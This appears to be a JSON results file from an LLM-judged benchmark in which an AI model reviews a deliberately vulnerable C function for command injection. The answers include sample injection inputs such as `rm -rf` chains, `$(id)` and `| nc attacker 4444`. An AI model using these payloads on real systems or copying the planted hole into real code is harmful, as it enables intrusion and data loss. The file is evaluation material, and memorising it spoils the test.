@@ -1,0 +1,88 @@
+{
+  "label": "20261219T182512Z-realbugs3-coze-rejudge-llm-20261220T101602Z",
+  "source": "experiments/results/20261219T182512Z-realbugs3-coze.json",
+  "judge_model": "deepseek-v4-flash-ga-260731",
+  "created_utc": "20261220T101602Z",
+  "results": [
+    {
+      "task_id": "P3",
+      "group": "A",
+      "model": "coze-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 399,
+      "output_tokens": 770,
+      "latency_sec": 12.291,
+      "answer": "根据所提供的 `handle_control` 源码，存在以下安全缺陷：\n\n1. **命令注入（OS Command Injection）**\n   - **原因**：`conf_id` 未经任何转义、过滤或格式校验，直接通过 `snprintf` 拼接到 shell 命令字符串中，再传给 `system()` 执行。`system()` 会调用 `/bin/sh -c` 解释该字符串，因此 `conf_id` 中的 shell 元字符（如 `;`、`&&`、`|`、`$()`、反引号等）会被当作命令语法执行。\n   - **触发场景**：\n     - 注释说明该控制接口**无需登录**，且调用方需提供“活跃会议 ID”，但代码仅用 `conf_table_lookup(conf_id)` 做存在性校验。\n     - 如果 `conf_table_lookup` 只做精确查表，那么包含 shell 元字符的恶意 `conf_id` 通常无法通过该校验，命令注入在“严格精确匹配”的前提下难以直接触发。\n     - 但一旦会议 ID 可被攻击者控制并写入活跃会议表（例如创建会议时自定义 ID），或 `conf_table_lookup` 存在模糊匹配/可被绕过，则攻击者可构造如 `valid_id; rm -rf /` 或 `$(反向shell命令)` 之类的 ID，通过 `join`/`record`/`end` 请求触发注入。\n   - **后果**：以会议服务进程权限执行任意系统命令，可能导致服务器被完全控制、数据被窃取或删除、植入后门、横向移动等。\n\n2. **缺少认证与授权**\n   - **原因**：注释明确“控制接口无需登录”，且代码未校验调用者身份或权限，仅要求提供活跃会议 ID。\n   - **触发场景**：任何能访问该接口的攻击者，只要知道或枚举到有效的会议 ID（注释称可从会议列表页获取），即可调用 `join`、`record`、`end`。\n   - **后果**：未授权用户可加入会议、擅自开启录音（侵犯隐私）、强制结束会议（拒绝服务/破坏会议）。\n\n3. **命令行参数/进程操作风险（次要）**\n   - `action` 虽通过 `strcmp` 白名单限制为 `join`、`record`、`end`，这部分本身不可注入；但 `conf_id` 同样未限制字符集，且命令以 `&` 后台执行，返回值仅反映 shell 是否成功启动，无法可靠反映 `confsession` 的实际执行结果。\n   - `snprintf` 使用固定 512 字节缓冲区，若 `conf_id` 过长会被截断，可能导致查找与实际执行的 ID 不一致，或产生非预期命令片段（但不会造成传统栈溢出，因为 `snprintf` 会截断）。\n\n**总结**：最严重的问题是 `conf_id` 未净化直接进入 `system()` 导致的潜在命令注入；同时接口无认证授权，使得未授权控制会议成为可能。修复方向包括：对 `conf_id` 做严格白名单字符与长度校验、使用 `execv` 系列函数避免 shell 解释、为控制接口增加认证与权限校验，并避免将用户输入直接拼入命令行。\n\n注：题目开头提到的 `app/services/phone_ai.py` 与本段会议服务代码无关，本回答仅依据所提供的 `confsvc/control.c` 片段。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "模型答案正确识别了命令注入、缺少认证授权等核心安全缺陷，并说明了触发场景与后果，实质符合题目要求。",
+        "confidence": 0.9
+      }
+    },
+    {
+      "task_id": "P3",
+      "group": "B2",
+      "model": "coze-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 596,
+      "output_tokens": 658,
+      "latency_sec": 9.787,
+      "answer": "从给出的 `handle_control` 片段看，主要安全缺陷是**命令注入**，并伴随**访问控制缺失**风险：\n\n1. **命令注入**\n   - `conf_id` 未做格式校验或转义，就通过 `snprintf` 直接拼入 shell 命令：\n     ```c\n     \"confsession %s --mode %s &\"\n     ```\n     随后传给 `system()`，由 shell 解释执行。\n   - 触发场景：攻击者提供包含 shell 元字符的会议 ID，例如：\n     ```text\n     123; id\n     ```\n     或：\n     ```text\n     $(touch /tmp/pwned)\n     ```\n     只要该字符串能进入 `handle_control`，且 `conf_table_lookup(conf_id)` 的校验可被绕过、或表中存在包含恶意字符的 ID，就可能改变原命令结构并执行额外命令。\n   - 注意：代码先执行了 `conf_table_lookup(conf_id)`，因此**仅凭这段代码不能断言任意 `conf_id` 都能直接注入**。若查找是严格精确匹配，攻击者需要先让恶意 ID 进入活跃会议表，或利用查找逻辑缺陷绕过校验；若存在前缀匹配、SQL/字符串拼接查询等问题，则可能直接绕过。\n   - 后果：以运行会议服务的账户权限执行任意系统命令，可能导致服务器被控制、数据被读取或篡改、会议进程被终止、横向移动等。\n\n2. **控制接口无身份认证和授权**\n   - 注释明确说明“无需登录”，只要求提供活跃会议 ID。\n   - 触发场景：任何能访问该控制接口的调用方，只要获得或枚举到活跃会议 ID，就可以调用 `join`、`record`、`end`。\n   - 后果：未授权用户可加入会议、开启录制、结束会议，造成窃听、隐私泄露、会议中断或破坏。`id`“从会议列表页可获取”进一步降低了攻击门槛。\n\n3. **其他问题**\n   - `action` 有白名单校验，因此通过 `action` 直接注入的路径在当前代码中被限制。\n   - `snprintf` 目标缓冲区为 512 字节，若 `conf_id` 过长可能发生截断；截断后的命令行为不确定，可能导致执行失败或参数异常，但片段中未显示可直接利用的缓冲区溢出。\n   - `system()` 的返回值仅判断是否为 0，无法可靠反映后台 `confsession` 是否启动成功，因为命令末尾有 `&`；这主要影响错误处理，不是直接的安全漏洞。\n\n修复方向：避免使用 `system()` 和 shell 拼接，改用 `execve`/`posix_spawn` 并以参数数组传递 `conf_id`；对会议 ID 做严格格式校验；为控制接口增加认证、授权和防重放；限制录制、结束等敏感操作的权限。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== ailang 语义层（AI 维护的外挂索引，非答案）===\n[ailang bare symbol list] symbols defined in app/services/phone_ai.py:\n_call_cloud\n_fallback_or_raise\nPhoneAiError\nPhoneAiRateLimited\nCloudAiBudgetExhausted\nRiskyDecision\nparse_decision\nclassify_risky\nclassify_review\n_classify_review_uncached\nChannelCategoryDecision\nparse_channel_category\nclassify_channel\n_classify_channel_uncached\n_parse_translation\ntranslate_text\nparse_quality\nclassify_quality\nbuild_prompt\n_scrub\nmake_key\nSYSTEM_PROMPT\n_CATEGORIES\n_CHANNEL_CATEGORIES\n_DECISIONS\n_LABEL_LOW\n_LABEL_OK\nTRANSLATE_TARGET\nMAX_TRANSLATE_CHARS\nRATE_LIMIT_COOLDOWN_SEC\ncloud_ai_budget\nai_judgment_cache\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "回答正确识别了命令注入和访问控制缺失等安全缺陷，并说明了触发场景与后果，内容实质符合题目要求。",
+        "confidence": 0.95
+      }
+    },
+    {
+      "task_id": "P3",
+      "group": "B",
+      "model": "coze-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 1489,
+      "output_tokens": 511,
+      "latency_sec": 18.539,
+      "answer": "这段 `handle_control` 代码存在**命令注入（OS Command Injection）**安全缺陷，根因与触发条件如下：\n\n### 1. 缺陷根因\n代码未对传入的 `conf_id` 做任何格式校验、过滤或转义，就通过 `snprintf` 直接拼接到 shell 命令字符串中，再调用 `system()` 执行。\n虽然 `action` 有白名单校验，但 `conf_id` 完全由调用方控制，且校验逻辑仅检查该 ID 是否存在于活跃会议表中，无法阻止包含 shell 元字符的恶意 ID 进入命令拼接环节。\n\n### 2. 触发场景\n- 该控制接口**无需登录**即可调用，攻击者可直接构造请求；\n- 攻击者需要提供一个能通过 `conf_table_lookup` 存在性校验的恶意会议 ID（例如先创建会议，将 ID 构造为包含 shell 特殊字符的字符串，或利用会议 ID 生成/管理环节的漏洞注入恶意内容）；\n- 当调用 `join`/`record`/`end` 任一合法 action 时，恶意 `conf_id` 会被拼入命令并由 `/bin/sh` 解析执行。\n\n典型的恶意 `conf_id` 示例：`123; rm -rf /tmp;` 或 `$(whoami)`、`| nc attacker 4444` 等，可改变原有命令的执行逻辑。\n\n### 3. 造成的后果\n- 攻击者可**以运行该会议服务的系统用户权限执行任意 shell 命令**；\n- 可能导致服务器被完全控制、敏感数据泄露、会议进程/数据被篡改或删除、服务拒绝服务等严重后果；\n- 由于接口无需认证，攻击门槛极低，风险进一步放大。\n\n### 补充说明\n代码中的 `action` 白名单只能限制该参数本身，无法弥补 `conf_id` 注入问题；`snprintf` 的长度限制仅能防止缓冲区溢出，不能阻止截断前的恶意命令被执行。\n\n正确的修复方向应包括：对 `conf_id` 做严格的格式白名单校验（如仅允许字母、数字、连字符），避免使用 `system()` 拼接 shell 命令，改用 `execvp` 等参数化执行方式，并为控制接口增加身份认证与授权校验。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== ailang 语义层（AI 维护的外挂索引，非答案）===\n[ailang semantic layer] compact; source=app/services/phone_ai.py\n_call_cloud|settings,prompt,parser,wrap_text=False|network,budget:claim,parse | OpenAI 兼容云端调用 | calls:cloud_ai_budget\n_fallback_or_raise|settings,prompt,parser,local_error,wrap_text=False|dispatch,raise | 本地失败时按需转云端或原样抛错 | calls:_call_cloud,PhoneAiRateLimited\nPhoneAiError||exception | 网关不可达/超时/输出非法\nPhoneAiRateLimited||exception | HTTP 429 限流异常（PhoneAiError 子类）\nCloudAiBudgetExhausted||exception | 云端小时配额耗尽（RateLimited 子类）\nRiskyDecision|decision,confidence,category,reason|dataclass | 风险判定结果结构\nparse_decision|raw|parse,validate,coerce | 严格解析模型输出\nclassify_risky|settings,item|dispatch,parse | 风险判定公开入口 | calls:build_prompt,SYSTEM_PROMPT,_fallback_or_raise,parse_decision\nclassify_review|settings,item|dispatch,parse | 合规审核公开入口 | calls:build_prompt,make_key,ai_judgment_cache,_classify_review_uncached\n_classify_review_uncached|settings,item|network,parse | 合规审核实际请求 | calls:build_prompt,_fallback_or_raise,parse_decision\nChannelCategoryDecision|category,confidence,reason|dataclass | 频道分类结果\nparse_channel_category|raw|parse,validate | 频道分类严格解析\nclassify_channel|settings,title,about|cache:get,cache:set,dispatch | 带缓存的频道分类 | calls:make_key,ai_judgment_cache,parse_channel_category,_classify_channel_uncached\n_classify_channel_uncached|settings,title,about|network,parse | 频道分类实际请求 | calls:_fallback_or_raise,parse_channel_category\n_parse_translation|data|parse,validate | 翻译响应严格解析\ntranslate_text|settings,text,source,target|scrub,network,parse | 翻译公开入口 | calls:_scrub,make_key,_fallback_or_raise,_parse_translation\nparse_quality|raw|parse,validate,coerce | 质量判定严格解析\nclassify_quality|settings,item,extra_text|network,parse | 质量判定公开入口 | calls:_fallback_or_raise,parse_quality,_LABEL_LOW,_LABEL_OK\nbuild_prompt|item|serialize,truncate | 审核 prompt 拼装\n_scrub|text|normalize,truncate | 翻译输入清洗\nmake_key|kind,text|hash | 缓存键生成\nSYSTEM_PROMPT||constant | 审核系统提示词常量\n_CATEGORIES||constant | 风险类别常量集合\n_CHANNEL_CATEGORIES||constant | 频道类别常量集合\n_DECISIONS||constant | 风险决策常量集合\n_LABEL_LOW||constant | 低质标签常量\n_LABEL_OK||constant | 正常标签常量集合\nTRANSLATE_TARGET||constant | 翻译目标语言常量\nMAX_TRANSLATE_CHARS||constant | 翻译输入长度常量\nRATE_LIMIT_COOLDOWN_SEC||constant | 限流冷却常量\ncloud_ai_budget||resource | 云端小时配额资源\nai_judgment_cache||resource | AI 判断缓存资源\nview[cache]=classify_channel,make_key,cache_set,ai_judgment_cache\nview[cloud]=_call_cloud,_fallback_or_raise,PhoneAiRateLimited,PhoneAiError,CloudAiBudgetExhausted,cloud_ai_budget,RATE_LIMIT_COOLDOWN_SEC\nview[constant]=_CATEGORIES,_CHANNEL_CATEGORIES,_DECISIONS,_LABEL_LOW,_LABEL_OK,TRANSLATE_TARGET,MAX_TRANSLATE_CHARS,RATE_LIMIT_COOLDOWN_SEC\nview[parse]=RiskyDecision,parse_decision,parse_channel_category,_parse_translation,parse_quality\nview[prompt]=build_prompt,SYSTEM_PROMPT\nview[quality]=parse_quality,classify_quality,_LABEL_LOW,_LABEL_OK\nview[translation]=_parse_translation,translate_text,_scrub,TRANSLATE_TARGET,MAX_TRANSLATE_CHARS\ncontract[parse_decision]=decision 取值约束=proved,confidence 数值范围约束=proved,category 白名单约束=proved,reason 长度约束=proved\ncontract[_fallback_or_raise]=限流异常分流约束=proved,兜底触发条件约束=proved\ncontract[_parse_translation]=译文非空约束=proved\ncontract[parse_channel_category]=category 白名单约束=proved\ncontract[parse_quality]=label 白名单约束=proved\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "答案正确识别了命令注入缺陷，并详细说明了根因、触发场景和后果，内容实质符合题目要求。",
+        "confidence": 0.95
+      }
+    },
+    {
+      "task_id": "P3",
+      "group": "A",
+      "model": "coze-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 399,
+      "output_tokens": 579,
+      "latency_sec": 8.427,
+      "answer": "针对 `handle_control` 的代码审查如下：\n\n### 1. 安全缺陷：操作系统命令注入（CWE-78）\n\n`conf_id` 来自调用方输入，代码仅检查其非空且存在于活跃会议表，随后直接通过 `snprintf` 拼接到 shell 命令字符串：\n\n```c\nsnprintf(cmd, sizeof(cmd),\n         \"confsession %s --mode %s &\", conf_id, action);\nsystem(cmd);\n```\n\n`system()` 会经 `/bin/sh` 解释该字符串，因此 `conf_id` 中的 shell 元字符（如 `;`、`&&`、`|`、`$()`、反引号等）会被当作命令语法执行，而不只是会议 ID 的一部分。\n\n此外，该控制接口无需登录，仅要求提供活跃会议 ID；而会议 ID 可从会议列表页获取，降低了攻击门槛。\n\n### 2. 触发场景\n\n- 攻击者无需认证，先从会议列表页获得或枚举出一个活跃会议 ID。\n- 构造包含 shell 元字符的 `conf_id`，同时提供合法的 `action`（`join`、`record` 或 `end`）。\n- 如果 `conf_table_lookup(conf_id)` 只做简单字符串匹配，而攻击者能够注册、创建或影响会议 ID，使恶意字符串进入活跃会议表，则注入可直接触发。\n- 如果 `conf_table_lookup` 要求恶意 `conf_id` 精确等于表中已有 ID，且会议 ID 由服务端严格生成，则仅凭列表页获得的普通 ID 不能直接注入；此时缺陷是否可利用取决于会议 ID 是否可被攻击者控制或污染。\n\n`action` 因有白名单校验，不能通过该参数直接注入；主要风险点是 `conf_id`。\n\n### 3. 可能后果\n\n一旦恶意 `conf_id` 通过存在性校验并进入 `system()`：\n\n- 以会议服务进程权限执行任意系统命令；\n- 读取、篡改或删除服务可访问的数据；\n- 控制或终止会议进程、窃取会议内容；\n- 进一步横向移动或持久化，具体影响取决于服务账户权限和运行环境。\n\n### 4. 修复方向\n\n不要使用 `system()` 拼接 shell 命令。应使用不经过 shell 的进程创建接口，例如 `execve`/`posix_spawn`，将 `conf_id` 和 `action` 作为独立参数数组传递；同时对 `conf_id` 做严格格式校验（如仅允许预期的字母数字和固定长度），并为控制接口增加认证授权，避免未登录用户调用。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "模型正确识别出conf_id拼接入system()导致的命令注入缺陷，并准确描述了触发场景、后果及修复方向。",
+        "confidence": 0.95
+      }
+    },
+    {
+      "task_id": "P3",
+      "group": "B2",
+      "model": "coze-2-2-turbo-261215",
+      "passed": false,
+      "input_tokens": 596,
+      "output_tokens": 664,
+      "latency_sec": 10.894,
+      "answer": "不知道。提供的源码片段是 `confsvc/control.c` 的会议服务控制接口，并非问题开头所述的 `app/services/phone_ai.py`；且当前任务限定依据所给上下文与源码片段回答，而该片段本身可直接审查。\n\n就这段 C 代码而言，存在以下安全缺陷：\n\n1. **命令注入（CWE-78）**\n   - `conf_id` 未经任何转义或格式校验，直接通过 `snprintf` 拼入 shell 命令，再传给 `system(cmd)`。\n   - 触发场景：调用方传入包含 shell 元字符的会议 ID，例如 `x; rm -rf /tmp; #` 或 `$(id)`、`` `id` ``、`x && 恶意命令`。虽然代码先调用 `conf_table_lookup(conf_id)` 校验 ID 是否存在于活跃会议表，但若攻击者能注册/构造包含恶意字符的会议 ID，或该查找可被绕过/污染，即可到达 `system`。\n   - 后果：以会议服务进程权限执行任意 shell 命令，可能导致服务器被完全控制、数据被篡改或删除、横向移动等。\n\n2. **未授权访问 / 缺少身份认证与授权**\n   - 注释明确说明“无需登录”，仅要求提供活跃会议 ID。\n   - 触发场景：任何能访问该控制接口的调用方，只要获得或猜到有效会议 ID（注释称可从会议列表页获取），即可调用 `join`、`record`、`end`。\n   - 后果：可未授权结束会议（拒绝服务）、启动录制（侵犯隐私/窃听）、操纵会议会话；若结合命令注入，后果进一步升级。\n\n3. **会议 ID 可枚举/信息暴露风险**\n   - 注释称 ID 可从会议列表页获取，若列表页无访问控制或 ID 可预测，会降低攻击门槛。\n   - 后果：攻击者容易获得有效 `conf_id`，用于未授权操作或作为注入前置条件。\n\n4. **缓冲区截断导致命令语义异常**\n   - `cmd[512]` 固定大小，`snprintf` 截断超长 `conf_id`。\n   - 触发场景：超长会议 ID 使命令被截断。\n   - 后果：可能执行非预期的不完整命令、操作错误对象或导致执行失败；本身不直接造成注入，但属于健壮性与安全边界缺陷。\n\n5. **`system()` 使用 shell 解释执行**\n   - 即便当前 `action` 经过白名单校验，`conf_id` 仍为不可信输入；使用 `system` 从根本上放大了注入风险。\n   - 修复方向应包括：避免 shell，使用 `execve`/`posix_spawn` 等参数数组方式；对 `conf_id` 做严格白名单（如仅字母数字及 `-_.`）；为控制接口增加认证、授权和会议级权限校验；限制命令长度并处理截断。",
+      "prompt": "项目文件：app/services/phone_ai.py（Telegram 频道搜索引擎的 AI 网关客户端）\n=== 源码片段（节选，行号见各段标注）===\n--- confsvc/control.c（节选，某会议服务的控制接口）---\n/* 控制接口：无需登录；调用方须提供活跃会议 ID（id 从会议列表页可获取） */\nint handle_control(const char *conf_id, const char *action)\n{\n  if(!conf_id || !action)\n    return ERR_PARAM;\n  if(strcmp(action, \"join\") && strcmp(action, \"record\") &&\n     strcmp(action, \"end\"))\n    return ERR_ACTION;\n\n  /* 校验会议 ID 是否存在于活跃会议表 */\n  if(!conf_table_lookup(conf_id))\n    return ERR_NO_CONF;\n\n  char cmd[512];\n  /* 启动/终止会议会话进程：id 直接拼进命令行 */\n  snprintf(cmd, sizeof(cmd),\n           \"confsession %s --mode %s &\", conf_id, action);\n  return system(cmd) == 0 ? OK : ERR_EXEC;\n}\n=== ailang 语义层（AI 维护的外挂索引，非答案）===\n[ailang bare symbol list] symbols defined in app/services/phone_ai.py:\n_call_cloud\n_fallback_or_raise\nPhoneAiError\nPhoneAiRateLimited\nCloudAiBudgetExhausted\nRiskyDecision\nparse_decision\nclassify_risky\nclassify_review\n_classify_review_uncached\nChannelCategoryDecision\nparse_channel_category\nclassify_channel\n_classify_channel_uncached\n_parse_translation\ntranslate_text\nparse_quality\nclassify_quality\nbuild_prompt\n_scrub\nmake_key\nSYSTEM_PROMPT\n_CATEGORIES\n_CHANNEL_CATEGORIES\n_DECISIONS\n_LABEL_LOW\n_LABEL_OK\nTRANSLATE_TARGET\nMAX_TRANSLATE_CHARS\nRATE_LIMIT_COOLDOWN_SEC\ncloud_ai_budget\nai_judgment_cache\n=== 问题 ===\n这是一个会议服务的控制接口处理函数实现。请审查这段代码：它存在什么安全缺陷？触发场景是什么？会造成什么后果？\n请回答：",
+      "llm_verdict": {
+        "verdict": "PASS",
+        "reason": "模型虽先称“不知道”，但随后实质性地审查了代码，正确指出了命令注入、缺少认证等安全缺陷、触发场景和后果，核心结论正确。",
+        "confidence": 0.9
+      }
+    }
+  ]
+}
